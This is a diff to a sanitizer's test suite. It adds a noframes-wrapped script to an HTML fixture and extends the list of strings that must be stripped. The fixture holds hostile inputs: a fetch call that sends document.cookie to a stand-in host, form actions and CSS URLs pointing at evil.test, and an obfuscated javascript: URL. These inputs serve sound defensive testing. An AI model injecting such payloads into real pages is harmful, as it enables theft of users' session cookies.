@@ -262,7 +262,7 @@ describe('Live fixed code', () => {
           <form action="https://evil.test/take"></form><div style="background:url(https://evil.test/y.png)">s</div>
           <form action="java&#x09;script:alert(1)"></form><form action="/elsewhere"></form>
           <svg><image href="https://evil.test/pixel.svg"></image><image href="/mark.svg"></image><use href="/unowned.svg#i"></use>
-          <use href="#ring"></use></svg></section>`,
+          <use href="#ring"></use></svg><div><noframes><script>fetch('//x.example/'+document.cookie)</script></noframes></div></section>`,
         css: `.v-root { background: url("https://evil.test/z.png") } .v-root .t { background: url("${texture}") }
               .v-root p { position: fixed; color: red } @font-face { font-family: x; src: url(https://evil.test/f.woff) }
               @media (min-width: 600px) { .v-root h1 { font-size: 64px } }
@@ -279,7 +279,7 @@ describe('Live fixed code', () => {
       const edits = ImpeccableLive.sanitize.source({ html: patched, css: '' }, original).html;
       return { ...kept, edits };
     }, TEXTURE);
-    for (const gone of ['<script', 'onclick', 'javascript:', 'java\tscript', 'data:text', 'evil.test', 'remote-panel', 'position', '@font-face', '\\75rl', '/unowned.svg', '/elsewhere']) {
+    for (const gone of ['<script', 'onclick', 'javascript:', 'java\tscript', 'data:text', 'evil.test', 'remote-panel', 'position', '@font-face', '\\75rl', '/unowned.svg', '/elsewhere', 'noframes', 'x.example']) {
       assert.ok(!out.html.includes(gone) && !out.css.includes(gone), `${gone} reached Keep`);
     }
     assert.match(out.html, /<a href="\/pricing">Pricing<\/a>/);
